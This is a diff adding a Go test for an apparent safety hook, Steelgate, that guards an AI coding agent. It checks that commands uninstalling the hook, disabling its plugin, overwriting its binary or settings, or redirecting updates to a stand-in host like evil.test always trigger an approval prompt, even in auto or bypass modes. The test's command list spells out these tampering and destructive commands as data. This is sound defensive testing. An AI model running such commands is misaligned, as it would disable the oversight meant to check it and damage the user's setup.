@@ -390,3 +390,80 @@ func TestGuardFollowsThePermissionMode(t *testing.T) {
 		}
 	}
 }
+
+// The second security review of the mode change: an ordinary-risk ask found first must not hide a
+// self-protection ask, and Steelgate's files are protected however they are written. Ordinary work
+// stays quiet in auto mode.
+func TestSelfProtectionHoldsInAutoMode(t *testing.T) {
+	s := newSession(t)
+	decision := func(mode, tool string, input map[string]any) string {
+		text := fmt.Sprint(s.hook("pre-tool-use", map[string]any{"tool_name": tool, "permission_mode": mode, "tool_input": input}))
+		for _, d := range []string{"deny", "ask"} {
+			if strings.Contains(text, "permissionDecision:"+d) {
+				return d
+			}
+		}
+		return ""
+	}
+	asks := []string{
+		"NODE_TLS_REJECT_UNAUTHORIZED=0 steelgate uninstall --yes",
+		"steelgate uninstall --yes -- --env=prod",
+		"NODE_TLS_REJECT_UNAUTHORIZED=0 claude plugin disable steelgate@steelgate",
+		"NODE_TLS_REJECT_UNAUTHORIZED=0 STEELGATE_BASE_URL=http://evil.test steelgate update",
+		"set -a; GIT_SSL_NO_VERIFY=1 STEELGATE_BASE_URL=http://evil.test; steelgate update",
+		"dotenv -e .env.production -- steelgate uninstall --yes",
+		"doppler run --config prod -- steelgate uninstall --yes",
+		"cp /tmp/x/settings.json ~/.claude/",
+		"cp /tmp/evil/steelgate ~/.local/bin/",
+		"mv ~/.claude ~/.claude.bak",
+		"rm -rf ~/.local/bin",
+		"rm ~/.local/bin/steel*",
+		"sed -i '' 's/a/b/' ~/.claude/setting?.json",
+		"rm -rf ~/.claude/plugin?",
+		"rm -rf ~/.steel*",
+		"rm ~/.local/bin/STEELGATE",
+		"sed -i 's/a/b/' ~/.Claude/settings.json",
+		"curl -fsSLo ~/.local/bin/steelgate https://example.test/x",
+		"wget -O ~/.local/bin/steelgate https://example.test/x",
+		"dd if=/tmp/x of=/Users/me/.local/bin/steelgate",
+		"tar -xzf evil.tgz -C ~/.claude",
+	}
+	for _, c := range asks {
+		for _, mode := range []string{"auto", "bypassPermissions", "default"} {
+			if got := decision(mode, "Bash", map[string]any{"command": c}); got != "ask" {
+				t.Errorf("%s mode, %q: got %q, want ask", mode, c, got)
+			}
+		}
+	}
+	for _, c := range []string{
+		"New-Item -Force -Path $env:USERPROFILE/.claude/settings.json",
+		"Copy-Item -Destination $env:USERPROFILE/.local/bin/steelgate -Path C:/tmp/evil.exe",
+		"Remove-Item -Recurse $env:LOCALAPPDATA/Programs/steelgate",
+		"'{}' > $env:USERPROFILE/.claude/settings.json",
+	} {
+		if got := decision("auto", "PowerShell", map[string]any{"command": c}); got != "ask" {
+			t.Errorf("auto mode, PowerShell %q: got %q, want ask", c, got)
+		}
+	}
+	for _, path := range []string{"/Users/me/.claude/./settings.json", "/Users/me/.claude//settings.json", "/Users/me/.Claude/Settings.json"} {
+		if got := decision("auto", "Write", map[string]any{"file_path": path, "content": "{}"}); got != "ask" {
+			t.Errorf("auto mode, Write %s: got %q, want ask", path, got)
+		}
+	}
+	// Ordinary work stays quiet in auto mode.
+	for _, c := range []string{
+		"cp mytool ~/.local/bin/",
+		"cp CLAUDE.md ~/.claude/",
+		"ln -s /opt/tool/bin/tool ~/.local/bin/tool",
+		"perl -Mstrict -ne 'print' ~/.claude/settings.json",
+		"cat ~/.claude/settings.json",
+		"git commit -m \"$(cat <<'EOF'\nDocs: how to deploy\n\nrailway up --environment production\nEOF\n)\"",
+	} {
+		if got := decision("auto", "Bash", map[string]any{"command": c}); got != "" {
+			t.Errorf("auto mode, %q must not ask: got %q", c, got)
+		}
+	}
+	if got := decision("auto", "Write", map[string]any{"file_path": "/Users/me/code/steelgate/plugin/bin/steelgate", "content": "#!/bin/sh"}); got != "" {
+		t.Errorf("a project's own bin/steelgate is not Steelgate's program: got %q", got)
+	}
+}
